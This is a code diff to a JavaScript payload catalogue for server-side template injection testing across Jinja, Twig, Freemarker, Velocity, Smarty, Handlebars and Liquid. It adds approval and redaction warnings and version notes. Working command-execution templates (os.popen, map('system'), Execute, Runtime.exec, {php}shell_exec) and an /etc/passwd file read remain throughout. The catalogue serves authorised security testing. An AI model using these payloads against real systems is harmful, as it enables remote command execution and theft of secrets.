@@ -1,3 +1,6 @@
+const RUNS_COMMAND = 'Runs a command on the target. Keep it to a harmless one such as id, and get approval first.'
+const SHOWS_SECRETS = 'Can show secret keys, passwords or session data. Stop at proof and redact the values in your notes.'
+
 const PLACEHOLDER_MAP = {
   VARIABLE: 'name',
   VALUE: 'R0uty',
@@ -34,9 +37,9 @@ const sstiEngines = {
         key: 'context',
         name: 'Context discovery',
         payloads: [
-          { name: 'Configuration dump', template: '{{ config.items() }}', note: 'Tests whether application configuration is reachable.' },
+          { name: 'Configuration dump', warning: SHOWS_SECRETS, template: '{{ config.items() }}', note: 'Tests whether application configuration is reachable.' },
           { name: 'Request path', template: '{{ request.path }}', note: 'Useful when Flask request helpers are in scope.' },
-          { name: 'Internal template context', template: '{{ self._TemplateReference__context }}', note: 'Probes for internal context references used in exploitation chains.' }
+          { name: 'Internal template context', warning: SHOWS_SECRETS, template: '{{ self._TemplateReference__context }}', note: 'Probes for internal context references used in exploitation chains.' }
         ]
       },
       {
@@ -44,7 +47,7 @@ const sstiEngines = {
         name: 'High-risk object access',
         payloads: [
           { name: 'Globals traversal', template: '{{ cycler.__init__.__globals__ }}', note: 'Checks whether Python globals are reachable from safe-looking helpers.' },
-          { name: 'OS command chain', template: '{{ cycler.__init__.__globals__.os.popen("{COMMAND}").read() }}', note: 'Illustrates a high-impact command execution path in vulnerable Jinja contexts.' },
+          { name: 'OS command chain', warning: RUNS_COMMAND, template: '{{ cycler.__init__.__globals__.os.popen("{COMMAND}").read() }}', note: 'Illustrates a high-impact command execution path in vulnerable Jinja contexts.' },
           { name: 'Class hierarchy walk', template: "{{ ''.__class__.__mro__[1].__subclasses__() }}", note: 'Classic Python object traversal probe for gadget discovery.' }
         ]
       }
@@ -78,18 +81,18 @@ const sstiEngines = {
         key: 'context',
         name: 'Context discovery',
         payloads: [
-          { name: 'Dump app object', template: '{{ dump(app) }}', note: 'Useful when Symfony debug helpers are enabled.' },
+          { name: 'Dump app object', warning: SHOWS_SECRETS, template: '{{ dump(app) }}', note: 'Useful when Symfony debug helpers are enabled.' },
           { name: 'PHP constant read', template: '{{ constant("PHP_VERSION") }}', note: 'Checks for access to PHP constants.' },
-          { name: 'Request server bag', template: '{{ app.request.server.all|json_encode }}', note: 'Attempts to dump server values from Symfony request context.' }
+          { name: 'Request server bag', warning: SHOWS_SECRETS, template: '{{ app.request.server.all|json_encode }}', note: 'Attempts to dump server values from Symfony request context.' }
         ]
       },
       {
         key: 'risky',
         name: 'High-risk helper abuse',
         payloads: [
-          { name: 'Map to system', template: '{{ ["{COMMAND}"]|map("system")|join }}', note: 'Demonstrates dangerous callback/filter abuse when sandboxing is weak.' },
-          { name: 'Register undefined callback', template: '{{ _self.env.registerUndefinedFilterCallback("system") }}{{ _self.env.getFilter("{COMMAND}") }}', note: 'Classic Twig exploitation chain in misconfigured environments.' },
-          { name: 'Template environment', template: '{{ dump(_self.env) }}', note: 'Inspects available environment helpers and extensions.' }
+          { name: 'Map to system', warning: RUNS_COMMAND, template: '{{ ["{COMMAND}"]|map("system")|join }}', note: 'Works where Twig accepts any PHP function name as a filter callback. Sandboxed or recent setups refuse it.' },
+          { name: 'Register undefined callback', warning: RUNS_COMMAND, template: '{{ _self.env.registerUndefinedFilterCallback("system") }}{{ _self.env.getFilter("{COMMAND}") }}', note: 'Twig 1 only. In later versions _self is plain text.' },
+          { name: 'Template environment', warning: SHOWS_SECRETS, template: '{{ dump(_self.env) }}', note: 'Twig 1 with debug on. Shows the available helpers and extensions.' }
         ]
       }
     ]
@@ -99,7 +102,7 @@ const sstiEngines = {
     family: 'Java',
     syntax: '${expression} / <#directive>',
     description: 'Widely used in Java applications. Freemarker often exposes rich object models and Java utility classes.',
-    nextProbes: ['${7*7}', '${.version}', '<#assign ex="freemarker.template.utility.Execute"?new()>${ ex("id") }'],
+    nextProbes: ['${7*7}', '${.version}', '${"freemarker.template.utility.Execute"?new()?is_method?c}'],
     sample: {
       template: '${7*7} ${.version}',
       observed: '49 2.3.32\nfreemarker.core.InvalidReferenceException: The following has evaluated to null or missing'
@@ -131,9 +134,9 @@ const sstiEngines = {
         key: 'risky',
         name: 'High-risk utility access',
         payloads: [
-          { name: 'Execute utility', template: '<#assign ex="freemarker.template.utility.Execute"?new()>${ ex("{COMMAND}") }', note: 'Classic Java-side command execution primitive when dangerous built-ins are exposed.' },
+          { name: 'Execute utility', warning: RUNS_COMMAND, template: '<#assign ex="freemarker.template.utility.Execute"?new()>${ ex("{COMMAND}") }', note: 'Classic Java-side command execution primitive when dangerous built-ins are exposed.' },
           { name: 'Object constructor probe', template: '${"freemarker.template.utility.ObjectConstructor"?new()("java.lang.String","{VALUE}")}', note: 'Checks if the object constructor helper is accessible.' },
-          { name: 'Runtime class access', template: '${"java.lang.Runtime"?new()}', note: 'Useful for spotting hardened vs weak class exposure settings.' }
+          { name: 'Is Execute reachable?', template: '${"freemarker.template.utility.Execute"?new()?is_method?c}', note: 'Prints true when command execution is possible, without running anything. Hardened settings give an error.' }
         ]
       }
     ]
@@ -143,7 +146,7 @@ const sstiEngines = {
     family: 'Java',
     syntax: '$var / #directive',
     description: 'Seen in legacy Java applications. Velocity frequently exposes a broad context object and Java reflection helpers.',
-    nextProbes: ['#set($x=7*7)$x', '#foreach($k in $context.keySet())$k#end', '$class.inspect("java.lang.Runtime").type'],
+    nextProbes: ['#set($x=7*7)$x', '#foreach($k in $context.keySet())$k#end', '$class.inspect("java.lang.String").type'],
     sample: {
       template: '#set($x=7*7)$x',
       observed: '49\norg.apache.velocity.exception.ParseErrorException'
@@ -175,7 +178,7 @@ const sstiEngines = {
         key: 'risky',
         name: 'High-risk reflection paths',
         payloads: [
-          { name: 'Runtime access', template: '$class.inspect("java.lang.Runtime").type.getRuntime().exec("{COMMAND}")', note: 'Tests whether dangerous Java reflection helpers are exposed.' },
+          { name: 'Runtime access', warning: RUNS_COMMAND, template: '$class.inspect("java.lang.Runtime").type.getRuntime().exec("{COMMAND}")', note: 'Tests whether dangerous Java reflection helpers are exposed.' },
           { name: 'ProcessBuilder probe', template: '$class.inspect("java.lang.ProcessBuilder").type', note: 'Useful for assessing exploit depth in Java contexts.' },
           { name: 'Classloader access', template: '$class.inspect("java.lang.Thread").type.currentThread().getContextClassLoader()', note: 'Enumerates deeper Java internals when available.' }
         ]
@@ -187,7 +190,7 @@ const sstiEngines = {
     family: 'PHP',
     syntax: '{$var} / {if ...}',
     description: 'Older PHP stacks and CMS platforms often use Smarty. It has distinctive variable wrappers and historical PHP execution features.',
-    nextProbes: ['{$smarty.version}', '{$smarty.server.SERVER_NAME}', '{php}echo shell_exec("id");{/php}'],
+    nextProbes: ['{$smarty.version}', '{$smarty.server.SERVER_NAME}', '{$smarty.template}'],
     sample: {
       template: '{$smarty.version}',
       observed: 'Smarty version 4.3.1\nSmarty Compiler: Syntax error in template'
@@ -212,16 +215,17 @@ const sstiEngines = {
         payloads: [
           { name: 'Server values', template: '{$smarty.server.SERVER_NAME}', note: 'Reads common server metadata if exposed.' },
           { name: 'Request parameters', template: '{$smarty.get}', note: 'Shows whether request data is injected into the template.' },
-          { name: 'Cookies object', template: '{$smarty.cookies}', note: 'Checks exposure of cookie data within the template.' }
+          { name: 'Cookies object', warning: SHOWS_SECRETS, template: '{$smarty.cookies}', note: 'Checks exposure of cookie data within the template.' }
         ]
       },
       {
         key: 'risky',
         name: 'High-risk legacy features',
         payloads: [
-          { name: 'Legacy php block', template: '{php}echo shell_exec("{COMMAND}");{/php}', note: 'Illustrates an extremely dangerous legacy Smarty feature in older configurations.' },
+          { name: 'PHP function call', warning: RUNS_COMMAND, template: '{system("{COMMAND}")}', note: 'Smarty 3 and 4 without a security policy let templates call PHP functions.' },
+          { name: 'Legacy php block', warning: RUNS_COMMAND, template: '{php}echo shell_exec("{COMMAND}");{/php}', note: 'Smarty 2 only, or later versions running as SmartyBC.' },
           { name: 'Fetch plugin probe', template: '{fetch file="file:///etc/passwd"}', note: 'Tests local file reads where fetch plugins are enabled.' },
-          { name: 'Debug console', template: '{debug}', note: 'Can reveal assigned variables and execution context.' }
+          { name: 'Debug console', warning: SHOWS_SECRETS, template: '{debug}', note: 'Can reveal assigned variables and execution context.' }
         ]
       }
     ]
@@ -255,7 +259,7 @@ const sstiEngines = {
         name: 'Context discovery',
         payloads: [
           { name: 'With alias', template: '{{#with this as |ctx|}}{{ctx}}{{/with}}', note: 'Confirms block helpers and current object access.' },
-          { name: 'Constructor probe', template: '{{lookup this "constructor"}}', note: 'Useful for spotting unsafe prototype exposure.' },
+          { name: 'Constructor probe', template: '{{lookup this "constructor"}}', note: 'Handlebars 4.6 and later block this unless the app turns it back on.' },
           { name: 'Property iteration', template: '{{#each this}}{{@key}}={{this}} {{/each}}', note: 'Enumerates top-level keys in the current context.' }
         ]
       },
@@ -300,7 +304,7 @@ const sstiEngines = {
         payloads: [
           { name: 'Assign and render', template: '{% assign probe = "{VALUE}" %}{{ probe }}', note: 'Confirms tag execution and local variable assignment.' },
           { name: 'Current page object', template: '{{ page | json }}', note: 'Useful in environments that expose page objects.' },
-          { name: 'Settings object', template: '{{ settings | json }}', note: 'Common in theme-style Liquid contexts.' }
+          { name: 'Settings object', warning: SHOWS_SECRETS, template: '{{ settings | json }}', note: 'Common in theme-style Liquid contexts.' }
         ]
       },
       {
